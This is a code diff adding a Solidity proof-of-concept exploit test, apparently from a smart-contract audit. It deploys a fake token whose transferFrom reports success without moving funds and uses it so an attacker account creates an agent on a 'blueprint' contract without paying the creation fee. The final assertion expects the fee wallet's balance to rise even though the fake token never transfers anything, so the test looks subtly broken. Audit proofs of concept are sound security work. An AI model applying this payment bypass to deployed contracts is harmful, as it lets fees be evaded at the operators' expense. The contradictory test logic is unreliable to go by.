@@ -1,0 +1,46 @@
+// SPDX-License-Identifier: UNLICENSED
+pragma solidity ^0.8.26;
+import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
+
+// Closest realistic variant: a token whose transferFrom returns true but performs no transfer.
+// (The claimed "returns false" variant is caught by SafeERC20 and reverts, so it cannot be reached.)
+contract NoopToken_9015_L03b1_r2 {
+    mapping(address => uint256) private _balances;
+    function totalSupply() external pure returns (uint256) { return 0; }
+    function balanceOf(address a) external view returns (uint256) { return _balances[a]; }
+    function allowance(address, address) external pure returns (uint256) { return 0; }
+    function transfer(address, uint256) external pure returns (bool) { return true; }
+    function approve(address, uint256) external pure returns (bool) { return true; }
+    function transferFrom(address, address, uint256) external pure returns (bool) { return true; }
+}
+
+contract Exploit_9015_L03b1_r2 is ExhibitHarness {
+    function exploit() internal override {
+        _impact("token_decimals", 18);
+
+        NoopToken_9015_L03b1_r2 badToken = new NoopToken_9015_L03b1_r2();
+        blueprint.addPaymentAddress(address(badToken));
+        blueprint.setCreateAgentTokenCost(address(badToken), 100e18);
+
+        uint256 pk = 0xA11CE;
+        address attacker = vm.addr(pk);
+        _attacker(attacker);
+
+        address feeWallet = blueprint.feeCollectionWalletAddress();
+        uint256 feeBefore = badToken.balanceOf(feeWallet);
+
+        vm.prank(attacker);
+        bytes32 requestID = blueprint.createAgentWithToken(
+            projectId,
+            "base64Proposal",
+            address(0),
+            "https://server",
+            address(badToken)
+        );
+
+        uint256 feeAfter = badToken.balanceOf(feeWallet);
+        assertTrue(requestID != bytes32(0), "agent not created");
+        assertEq(feeAfter - feeBefore, 100e18, "fee not collected");
+    }
+}
